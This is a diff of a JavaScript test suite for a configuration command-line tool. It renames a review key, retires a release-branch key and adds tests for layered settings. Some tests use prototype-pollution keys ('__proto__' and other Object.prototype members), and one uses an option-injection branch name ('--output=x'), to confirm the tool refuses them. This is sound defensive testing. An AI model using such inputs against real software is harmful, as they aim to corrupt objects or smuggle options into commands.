   assert.match(refused.detail[0].error, /authorize/);
 
@@ -951,7 +951,7 @@ test('SCP-01: a fixture schema marking a DIFFERENT key refuses that key', () => 
   assert.deepEqual(
     JSON.parse(runWithSchema(['check', '--global', 'workflow.config_menu=true'], fixture).stdout), { ok: true });
   // ...and the marked one refuses through that face with the same entry.
-  const inspected = JSON.parse(runWithSchema(['check', '--global', 'review.mode=true'], fixture).stdout);
+  const inspected = JSON.parse(runWithSchema(['check', '--global', 'review.consult.tier=true'], fixture).stdout);
   assert.deepEqual(inspected.detail[0], refused.detail[0]);
   // The refused --global set auto-creates nothing: no write happened at all.
   assert.equal(existsSync(join(dir, 'no-global-schema.json')), false);
@@ -972,7 +972,7 @@ test('SCP-01: the SHIPPED keys carrying the marker are the ones that authorize, 
   // the user's half of a two-layer opt-in, so it must be settable there.
   const shipped = JSON.parse(readFileSync(join(dirname(CONFIG), '..', 'config.schema.json'), 'utf8')).keys;
   assert.deepEqual(Object.keys(shipped).filter((k) => shipped[k].repo_only === true),
-    ['git.release_branch_name', 'git.forge_repo', 'testing.scope', 'testing.coverage.lines', 'testing.coverage.branches',
+    ['git.forge_repo', 'testing.scope', 'testing.coverage.lines', 'testing.coverage.branches',
       'testing.coverage.statements', 'testing.coverage.include', 'testing.coverage.exclude',
       'testing.coverage.commands', 'testing.strong_areas', 'testing.required_jobs']);
 
@@ -986,8 +986,8 @@ test('SCP-01: the SHIPPED keys carrying the marker are the ones that authorize, 
   }
 
   const srcRepo = Object.keys(shipped).filter((k) => shipped[k].src === 'repo');
-  assert.equal(srcRepo.length, 21, JSON.stringify(srcRepo));
-  for (const k of ['review.mode', 'git.auto_branch', 'git.auto_close']) {
+  assert.equal(srcRepo.length, 20, JSON.stringify(srcRepo));
+  for (const k of ['review.triggers.plan.gate', 'git.auto_branch', 'git.auto_close']) {
     assert.ok(srcRepo.includes(k), `${k} carries src:"repo"`);
   }
   assert.deepEqual(srcRepo.filter((k) => shipped[k].repo_only !== undefined), []);
@@ -1030,7 +1030,7 @@ test('set: the WRITE face refuses the same value and writes nothing', () => {
   // before the read-modify-write, which is the atomicity contract checkPairs
   // already holds for retired and surface keys.
   const repo = join(dir, 'effort-write.json');
-  writeFileSync(repo, JSON.stringify({ review: { mode: 'adjudicated' } }, null, 2) + '\n');
+  writeFileSync(repo, JSON.stringify({ review: { consult: { tier: 'flagship' } } }, null, 2) + '\n');
   const before = readFileSync(repo, 'utf8');
   const r = run(['set', '--file', repo, 'roles.cad-executor.effort=ultra'],
     join(dir, 'effort-no-global.json'));
@@ -1043,12 +1043,12 @@ test('set: the WRITE face refuses the same value and writes nothing', () => {
 
 test('set: an accepted rung is written into the config layer, not the plugin', () => {
   const repo = join(dir, 'effort-write-ok.json');
-  writeFileSync(repo, JSON.stringify({ review: { mode: 'adjudicated' } }, null, 2) + '\n');
+  writeFileSync(repo, JSON.stringify({ review: { consult: { tier: 'flagship' } } }, null, 2) + '\n');
   const r = run(['set', '--file', repo, 'roles.cad-verifier.effort=xhigh'],
     join(dir, 'effort-no-global.json'));
   assert.equal(r.ok, true);
   assert.deepEqual(JSON.parse(readFileSync(repo, 'utf8')),
-    { review: { mode: 'adjudicated' }, roles: { 'cad-verifier': { effort: 'xhigh' } } });
+    { review: { consult: { tier: 'flagship' } }, roles: { 'cad-verifier': { effort: 'xhigh' } } });
 });
 
 test('validate: a whole config carrying a bad start rung names the key', () => {
@@ -1149,14 +1149,14 @@ test('a grammar marker the registry does not hold is an ERROR, never a silent pa
   writeFileSync(fixture, JSON.stringify({
     _meta: { note: 'fixture: one key names a grammar the registry does not hold' },
     keys: {
-      'review.mode': { type: 'string_or_null', default: null, grammar: 'no_such_grammar', purpose: 'the marked one' },
+      'review.consult.tier': { type: 'string_or_null', default: null, grammar: 'no_such_grammar', purpose: 'the marked one' },
       'workflow.config_menu': { type: 'string_or_null', default: null, purpose: 'the unmarked sibling' },
     },
   }));
-  const refused = JSON.parse(runWithSchema(['check', 'review.mode=anything-at-all'], fixture).stdout);
+  const refused = JSON.parse(runWithSchema(['check', 'review.consult.tier=anything-at-all'], fixture).stdout);
   assert.equal(refused.ok, false);
   assert.equal(refused.reason, 'invalid');
-  assert.equal(refused.detail[0].key, 'review.mode');
+  assert.equal(refused.detail[0].key, 'review.consult.tier');
   assert.match(refused.detail[0].error, /unknown schema grammar no_such_grammar/);
   // The unmarked sibling with the same type accepts the same value, so what
   // refused is the marker and not the type.
@@ -1189,7 +1189,7 @@ test('workflow.lint_command: `=null` clears it; a bare `=` writes the empty stri
   // validate, and both read as "nothing to run" at the one prose reader - this
   // row pins which is which rather than assuming the friendlier one.
   const file = join(dir, 'lint-clear.json');
-  const gpath = join(dir, 'lint-clear-global.json');
+  const gpath = file;
   writeFileSync(file, JSON.stringify({ workflow: { lint_command: 'npm run lint' } }));
   assert.equal(run(['set', '--file', file, 'workflow.lint_command=null'], gpath).ok, true);
   assert.equal(JSON.parse(readFileSync(file, 'utf8')).workflow.lint_command, null);
@@ -1354,7 +1354,7 @@ test('validate: a hostile __proto__ key is REPORTED, not skipped as an annotatio
   // (The shipped arm above pins this too; repeated here because THIS is the
   // change that could have taken it out.)
   const annotated = join(dir, 'cfg01-validate-meta.json');
-  writeFileSync(annotated, JSON.stringify({ _meta: { note: 'hand-edited' }, review: { mode: 'panel' } }));
+  writeFileSync(annotated, JSON.stringify({ _meta: { note: 'hand-edited' }, review: { consult: { tier: 'balanced' } } }));
   const m = run(['validate', '--file', annotated], gpath);
   assert.equal(m.ok, true, JSON.stringify(m.errors));
   assert.equal(m.checked, 1);
@@ -1607,7 +1607,7 @@ test('check: null is still refused at the write face - a gate is a closed enum',
   assert.equal(r.ok, false);
   assert.equal(r.reason, 'invalid');
   assert.equal(r.detail[0].key, 'review.triggers.diff.gate');
-  assert.match(r.detail[0].error, /must be one of: off, advisory, deferred, blocking, adjudicated/);
+  assert.match(r.detail[0].error, /must be one of: off, advisory, blocking, adjudicated/);
 });
 
 // --- stakes is a key this seam no longer holds (D-06) -------------------------
@@ -1622,7 +1622,7 @@ test('check: null is still refused at the write face - a gate is a closed enum',
 
 /** A repo layer that has NOT run the roles migration - it still carries the key. */
 const stakesCarrying = join(dir, 'stakes-carrying.json');
-writeFileSync(stakesCarrying, JSON.stringify({ stakes: 'critical', review: { mode: 'adjudicated' } }));
+writeFileSync(stakesCarrying, JSON.stringify({ stakes: 'critical', review: { consult: { tier: 'flagship' } } }));
 
 test('get: stakes is an unknown key at exit 1, not a value read out of the layer', () => {
   const { status, json } = runStatus(['get', '--file', stakesCarrying, 'stakes'],
@@ -1644,7 +1644,7 @@ test('get: the KEYLESS full read answers no stakes value, and warns about the ke
   const r = run(['get', '--file', stakesCarrying], join(dir, 'stakes-no-global.json'));
   assert.equal(r.ok, true);
   assert.equal('stakes' in r.values, false, 'the schema no longer holds the key');
-  assert.equal(r.values['review.mode'], 'adjudicated'); // its live sibling still reads
+  assert.equal(r.values['review.consult.tier'], 'flagship'); // its live sibling still reads
   const named = (r.warnings || []).filter((w) => /"stakes"/.test(w));
   assert.equal(named.length, 1, JSON.stringify(r.warnings));
   assert.match(named[0], /retired in v3\.7\.12/);
@@ -1724,7 +1724,7 @@ test('get: every Object.prototype member is refused as an unknown key at exit 1'
 test('get: a mix of a real key and a prototype member refuses, never answers for one', () => {
   const gpath = join(dir, 'proto-mixed-no-global.json');
   const { status, json } = runStatus(
-    ['get', '--file', join(dir, 'proto-mixed-absent.json'), 'review.mode', '__proto__'], gpath);
+    ['get', '--file', join(dir, 'proto-mixed-absent.json'), 'review.consult.tier', '__proto__'], gpath);
   assert.equal(json.ok, false, JSON.stringify(json));
   assert.equal(json.reason, 'unknown-key');
   assert.deepEqual(json.detail, ['__proto__']);   // names the offender, not the pair
@@ -1736,9 +1736,9 @@ test('get: a mix of a real key and a prototype member refuses, never answers for
 
 test('get: the repair costs a live key nothing - one named and the keyless read both answer', () => {
   const gpath = join(dir, 'proto-live-no-global.json');
-  const one = runStatus(['get', '--file', join(dir, 'proto-live-absent.json'), 'review.mode'], gpath);
+  const one = runStatus(['get', '--file', join(dir, 'proto-live-absent.json'), 'review.consult.tier'], gpath);
   assert.equal(one.json.ok, true, JSON.stringify(one.json));
-  assert.equal(one.json.values['review.mode'], 'adjudicated');
+  assert.equal(one.json.values['review.consult.tier'], 'flagship');
   assert.equal(one.status, 0);
 
   // The keyless arm walks Object.keys(SCHEMA), which yields own keys only, so
@@ -1747,7 +1747,7 @@ test('get: the repair costs a live key nothing - one named and the keyless read 
   assert.equal(all.json.ok, true, JSON.stringify(all.json).slice(0, 200));
   const schemaKeys = Object.keys(run(['keys']).keys);
   assert.deepEqual(Object.keys(all.json.values), schemaKeys);
-  assert.equal(all.json.values['review.mode'], 'adjudicated');
+  assert.equal(all.json.values['review.consult.tier'], 'flagship');
   assert.equal(all.status, 0);
 });
 
@@ -1813,14 +1813,14 @@ test('unset removes the named key from the file and leaves its siblings alone', 
   // drops it: `unset` is schema-blind by design, so this row asserts the same
   // thing before and after the key is retired.
   const f = join(dir, 'unset-basic.json');
-  writeFileSync(f, JSON.stringify({ stakes: 'critical', review: { mode: 'single' } }, null, 2) + '\n');
+  writeFileSync(f, JSON.stringify({ stakes: 'critical', review: { consult: { tier: 'cheap' } } }, null, 2) + '\n');
   const r = run(['unset', '--file', f, 'stakes']);
   assert.equal(r.ok, true, JSON.stringify(r));
   assert.equal(r.file, f);
   assert.deepEqual(r.removed, ['stakes']);
   const after = JSON.parse(readFileSync(f, 'utf8'));
   assert.equal(Object.hasOwn(after, 'stakes'), false, 'the key is still in the file');
-  assert.equal(after.review.mode, 'single', 'a sibling key was taken with it');
+  assert.equal(after.review.consult.tier, 'cheap', 'a sibling key was taken with it');
 });
 
 test('unset on a key the file does not hold writes NO bytes at all (AC3)', () => {
@@ -1829,7 +1829,7 @@ test('unset on a key the file does not hold writes NO bytes at all (AC3)', () =>
   // no-op that still called atomicWrite would reformat it and move the digest
   // while truthfully reporting `removed: []`.
   const f = join(dir, 'unset-noop.json');
-  writeFileSync(f, '{"review":{"mode":"panel"}}');
+  writeFileSync(f, '{"review":{"consult":{"tier":"balanced"}}}');
   const before = sha256(f);
   const r = run(['unset', '--file', f, 'stakes']);
   assert.equal(r.ok, true, JSON.stringify(r));
@@ -1840,7 +1840,7 @@ test('unset on a key the file does not hold writes NO bytes at all (AC3)', () =>
 test('unset --global edits the user-global file and nothing else', () => {
   const gpath = join(dir, 'unset-global.json');
   const other = join(dir, 'unset-global-bystander.json');
-  writeFileSync(gpath, JSON.stringify({ stakes: 'shipped', review: { mode: 'single' } }, null, 2) + '\n');
+  writeFileSync(gpath, JSON.stringify({ stakes: 'shipped', review: { consult: { tier: 'cheap' } } }, null, 2) + '\n');
   // The same key in a second file, so "edits the global layer" is proved
   // against a file that would also have matched the key had the selection gone
   // to the wrong layer.
@@ -1900,7 +1900,7 @@ test('unset removes a key the schema does not carry - the whole reason it exists
   // validated too, the migration D-06 designs would have no seam at all.
   const f = join(dir, 'unset-unknown.json');
   writeFileSync(f, JSON.stringify(
-    { review: { mode: 'single' }, risk: { override: { auth: true } }, made_up_key: 1 }, null, 2) + '\n');
+    { review: { consult: { tier: 'cheap' } }, risk: { override: { auth: true } }, made_up_key: 1 }, null, 2) + '\n');
   const before = run(['validate', '--file', f]);
   assert.equal(before.ok, false, 'the fixture was supposed to be a file validate refuses');
 
@@ -1908,7 +1908,7 @@ test('unset removes a key the schema does not carry - the whole reason it exists
   assert.equal(r.ok, true, JSON.stringify(r));
   assert.deepEqual(r.removed, ['risk.override.auth', 'made_up_key']);
   const after = JSON.parse(readFileSync(f, 'utf8'));
-  assert.equal(after.review.mode, 'single');
+  assert.equal(after.review.consult.tier, 'cheap');
   assert.equal(Object.hasOwn(after, 'made_up_key'), false);
   // The emptied container is left where it is, and that is the whole reason
   // this arm ends on a validate: `flatten` skips an object with no entries, so
@@ -1921,13 +1921,13 @@ test('unset removes a key the schema does not carry - the whole reason it exists
 test('unset reports only the keys that were actually there', () => {
   const f = join(dir, 'unset-partial.json');
   writeFileSync(f, JSON.stringify(
-    { review: { mode: 'panel' }, model: { escalate_on_failure: true } }, null, 2) + '\n');
+    { review: { consult: { tier: 'balanced' } }, model: { escalate_on_failure: true } }, null, 2) + '\n');
   const r = run(['unset', '--file', f,
-    'model.escalate_on_failure', 'model.nothing_here', 'review.mode']);
+    'model.escalate_on_failure', 'model.nothing_here', 'review.consult.tier']);
   assert.equal(r.ok, true, JSON.stringify(r));
-  assert.deepEqual(r.removed, ['model.escalate_on_failure', 'review.mode'],
+  assert.deepEqual(r.removed, ['model.escalate_on_failure', 'review.consult.tier'],
     'removed[] is the receipt for what was there, not an echo of what was asked');
-  assert.deepEqual(JSON.parse(readFileSync(f, 'utf8')), { review: {}, model: {} });
+  assert.deepEqual(JSON.parse(readFileSync(f, 'utf8')), { review: { consult: {} }, model: {} });
 });
 
 test('unset walks OWN properties only, and still reaches a literal __proto__ key', () => {
@@ -1935,7 +1935,7 @@ test('unset walks OWN properties only, and still reaches a literal __proto__ key
   // `node[part]` walk would have found - `toString` a function to delete,
   // `constructor.name` a path into Object itself.
   const clean = join(dir, 'unset-proto-none.json');
-  writeFileSync(clean, '{"review":{"mode":"panel"}}');
+  writeFileSync(clean, '{"review":{"consult":{"tier":"balanced"}}}');
   const before = sha256(clean);
   for (const key of [...PROTO_MEMBERS, 'constructor.name']) {
     const r = run(['unset', '--file', clean, key]);
@@ -1949,7 +1949,7 @@ test('unset walks OWN properties only, and still reaches a literal __proto__ key
   // `"__proto__"` key as an own data property, so that one spelling really can
   // sit in a config file and really must be removable.
   const held = join(dir, 'unset-proto-own.json');
-  writeFileSync(held, '{"__proto__":1,"review":{"mode":"panel"}}');
+  writeFileSync(held, '{"__proto__":1,"review":{"consult":{"tier":"balanced"}}}');
   const r = run(['unset', '--file', held, '__proto__']);
   assert.equal(r.ok, true, JSON.stringify(r));
   assert.deepEqual(r.removed, ['__proto__']);
@@ -2107,7 +2107,7 @@ function assertRetiredWarning(w, key) {
 }
 
 test('get: each of the four legacy switches in the repo layer warns once and names both unset commands', () => {
-  const r = getTesting('retired-repo', { workflow: allOn }, undefined, ['review.mode']);
+  const r = getTesting('retired-repo', { workflow: allOn }, undefined, ['review.consult.tier']);
   for (const key of FOUR_SWITCHES) {
     const w = retiredWarnings(r, key);
     assert.equal(w.length, 1, `${key}: ${JSON.stringify(r.warnings)}`);
@@ -2116,7 +2116,7 @@ test('get: each of the four legacy switches in the repo layer warns once and nam
 });
 
 test('get: a legacy switch in the user-global layer warns once, and false is still a fault', () => {
-  const r = getTesting('retired-global', {}, { workflow: { test_evidence: false } }, ['review.mode']);
+  const r = getTesting('retired-global', {}, { workflow: { test_evidence: false } }, ['review.consult.tier']);
   const w = retiredWarnings(r, 'workflow.test_evidence');
   assert.equal(w.length, 1, JSON.stringify(r.warnings));
   assertRetiredWarning(w[0], 'workflow.test_evidence');
@@ -2161,7 +2161,7 @@ test('set and check refuse each legacy switch at either layer with the retired t
     assert.equal(existsSync(gpath), false, key);
 
     const f = join(dir, `retired-set-${key}-repo.json`);
-    writeFileSync(f, '{"review":{"mode":"single"}}');
+    writeFileSync(f, '{"review":{"consult":{"tier":"cheap"}}}');
     const before = sha256(f);
     const r = run(['set', '--file', f, `${key}=true`], gpath);
     assert.equal(r.ok, false, key);
@@ -2179,10 +2179,10 @@ test('a file holding a legacy switch still takes a set of another key, and unset
   const gpath = join(dir, 'retired-held-global.json');
   writeFileSync(f, JSON.stringify({ workflow: { test_attack: true } }));
   writeFileSync(gpath, JSON.stringify({ workflow: { independent_rerun: false } }));
-  const s = run(['set', '--file', f, 'review.mode=single'], gpath);
+  const s = run(['set', '--file', f, 'review.consult.tier=cheap'], gpath);
   assert.equal(s.ok, true, JSON.stringify(s));
   assert.equal(JSON.parse(readFileSync(f, 'utf8')).workflow.test_attack, true);
-  const sg = run(['set', '--global', 'review.mode=panel'], gpath);
+  const sg = run(['set', '--global', 'review.consult.tier=balanced'], gpath);
   assert.equal(sg.ok, true, JSON.stringify(sg));
 
   const u = run(['unset', '--file', f, 'workflow.test_attack'], gpath);
@@ -2191,7 +2191,7 @@ test('a file holding a legacy switch still takes a set of another key, and unset
   const ug = run(['unset', '--global', 'workflow.independent_rerun'], gpath);
   assert.equal(ug.ok, true, JSON.stringify(ug));
   assert.deepEqual(ug.removed, ['workflow.independent_rerun']);
-  const after = run(['get', '--file', f, 'review.mode'], gpath);
+  const after = run(['get', '--file', f, 'review.consult.tier'], gpath);
   assert.equal(after.warnings, undefined, JSON.stringify(after.warnings));
 });
 
@@ -2204,9 +2204,9 @@ test('get: a retired model.* key at either layer warns naming its roles replacem
   for (const layer of ['repo', 'global']) {
     const repo = join(dir, `retired-model-get-${layer}-repo.json`);
     const gpath = join(dir, `retired-model-get-${layer}-global.json`);
-    writeFileSync(repo, JSON.stringify(layer === 'repo' ? RETIRED_MODEL_CONFIG : { review: { mode: 'single' } }));
+    writeFileSync(repo, JSON.stringify(layer === 'repo' ? RETIRED_MODEL_CONFIG : { review: { consult: { tier: 'cheap' } } }));
     writeFileSync(gpath, JSON.stringify(layer === 'global' ? RETIRED_MODEL_CONFIG : {}));
-    const r = run(['get', '--file', repo, 'review.mode'], gpath);
+    const r = run(['get', '--file', repo, 'review.consult.tier'], gpath);
     assert.equal(r.ok, true, layer);
     for (const [key, replacement] of [['model.effort.cad-executor', 'roles.cad-executor.effort'],
       ['model.overrides.cad-executor', 'roles.cad-executor.model']]) {
@@ -2240,8 +2240,8 @@ test('set refuses a retired model.* key at either layer with one text, while set
     assert.equal(sha256(gpath), gBefore, key);
     assert.equal(sha256(f), fBefore, key);
 
-    assert.equal(run(['set', '--file', f, 'review.mode=single'], gpath).ok, true, key);
-    assert.equal(run(['set', '--global', 'review.mode=panel'], gpath).ok, true, key);
+    assert.equal(run(['set', '--file', f, 'review.consult.tier=cheap'], gpath).ok, true, key);
+    assert.equal(run(['set', '--global', 'review.consult.tier=balanced'], gpath).ok, true, key);
     const u = run(['unset', '--file', f, key], gpath);
     assert.equal(u.ok, true, JSON.stringify(u));
     assert.deepEqual(u.removed, [key]);
@@ -2271,22 +2271,59 @@ test('branch_name grammar: an accepted name is never one reap then refuses as ba
   }
 });
 
-test('set: the release branch key takes a themed name or null, refuses an option, and is repo-only', () => {
+test('set refuses the retired release branch key while a stored name still reads quietly', () => {
   const key = 'git.release_branch_name';
   const gp = join(dir, 'no-global-ibn.json');
   const repo = join(dir, 'rbn-repo.json');
-  writeFileSync(repo, '{}');
-  assert.equal(run(['set', '--file', repo, `${key}=${JSON.stringify('seldon/hardin')}`], gp).ok, true);
+  writeFileSync(repo, JSON.stringify({ git: { release_branch_name: 'seldon/hardin' } }));
+  const got = run(['get', '--file', repo, key], gp);
+  assert.equal(got.values[key], 'seldon/hardin');
+  assert.equal(got.warnings, undefined);
+  assert.match(run(['set', '--file', repo, `${key}=release/v1`], gp).detail[0].error, /retired/);
   assert.equal(JSON.parse(readFileSync(repo, 'utf8')).git.release_branch_name, 'seldon/hardin');
   const refused = run(['set', '--file', repo, `${key}=${JSON.stringify('--output=x')}`], gp);
   assert.equal(refused.ok, false);
   assert.equal(refused.reason, 'invalid');
   assert.equal(JSON.parse(readFileSync(repo, 'utf8')).git.release_branch_name, 'seldon/hardin');
-  assert.equal(run(['set', '--file', repo, `${key}=null`], gp).ok, true);
-  assert.equal(JSON.parse(readFileSync(repo, 'utf8')).git.release_branch_name, null);
+  assert.equal(run(['set', '--file', repo, `${key}=null`], gp).ok, false);
+  assert.equal(JSON.parse(readFileSync(repo, 'utf8')).git.release_branch_name, 'seldon/hardin');
   const global = run(['set', '--global', `${key}=${JSON.stringify('seldon/hardin')}`], gp);
   assert.equal(global.ok, false);
   assert.equal(global.detail[0].key, key);
-  assert.match(global.detail[0].error, /--file/);
+  assert.match(global.detail[0].error, /retired/);
   assert.equal(existsSync(gp), false);
+});
+
+test('set routes user keys intact and rejects a mixed or explicitly misplaced batch before writing', () => {
+  const gp = join(dir, 'user.json');
+  const file = join(dir, 'project.json');
+  writeFileSync(file, '{}');
+  const pairs = ['workflow.test_command=npm run x,y', 'workflow.lint_command=lint', 'review.key_file=/a,b'];
+  assert.equal(run(['set', ...pairs, 'testing.scope=focused'], gp).ok, false);
+  assert.equal(run(['set', '--file', file, ...pairs], gp).ok, false);
+  assert.equal(existsSync(gp), false);
+  assert.equal(readFileSync(file, 'utf8'), '{}');
+  assert.equal(run(['set', ...pairs], gp).file, gp);
+  assert.deepEqual(run(['get', '--file', file, ...pairs.map((p) => p.split('=')[0])], gp).values,
+    { 'workflow.test_command': 'npm run x,y', 'workflow.lint_command': 'lint', 'review.key_file': '/a,b' });
+});
+
+test('set writes the rendered testing policy, preserving commas, and leaves unchanged bytes alone', () => {
+  const home = join(dir, 'accepted', '.planning');
+  mkdirSync(home, { recursive: true });
+  const file = join(home, 'config.json');
+  const gp = join(dir, 'no-policy-global.json');
+  writeFileSync(file, '{}');
+  const args = ['set', '--file', file, 'testing.scope=focused', 'testing.coverage.commands=["run a,b","check"]'];
+  const result = run(args, gp);
+  assert.equal(result.policy, join(dirname(home), '.github/cadence/coverage-policy.json'));
+  const policy = JSON.parse(readFileSync(result.policy));
+  assert.deepEqual(policy.coverage.commands, ['run a,b', 'check']);
+  assert.equal(policy.coverage.lines, 85);
+  const compact = JSON.stringify(JSON.parse(readFileSync(file)));
+  writeFileSync(file, compact);
+  assert.deepEqual(run(args, gp).changed, []);
+  assert.equal(readFileSync(file, 'utf8'), compact);
+  run(['unset', '--file', file, 'testing.coverage.commands'], gp);
+  assert.deepEqual(JSON.parse(readFileSync(result.policy)).coverage.commands, []);
 });
